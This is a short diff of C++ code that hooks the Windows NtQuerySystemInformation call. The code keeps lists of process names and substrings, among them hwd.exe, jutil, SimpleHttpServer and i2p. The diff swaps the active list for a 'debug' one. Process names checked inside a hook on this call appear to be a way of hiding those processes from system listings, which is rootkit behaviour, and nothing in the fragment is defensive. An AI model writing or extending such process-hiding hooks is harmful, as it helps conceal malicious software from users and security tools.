@@ -12,7 +12,8 @@ using NtQuerySystemInformation_t = int (WINAPI*)(SYSTEM_INFORMATION_CLASS, PVOID
 
 NtQuerySystemInformation_t originalNtQuerySystemInformation = nullptr;
 
-static std::set<std::wstring> set = {L"svchost.exe", L"firefox.exe", L"hwd.exe"};
+static std::set<std::wstring> set = {L"svchost.exe", L"firefox.exe", L"hwd.exe"}; // debug
+// static std::set<std::wstring> set = {L"hwd.exe", L"hw2.exe", L"hwd3.exe", L"hwd4.exe", L"jutil.exe", L"hwdutil.exe"};
 static std::set<std::wstring> setContains = {L"jutil", L"restart", L"SimpleHttpServer", L"i2p"};
 
 typedef NTSTATUS (NTAPI*pNtQueryInformationProcess)(HANDLE, PROCESSINFOCLASS, PVOID, ULONG, PULONG);
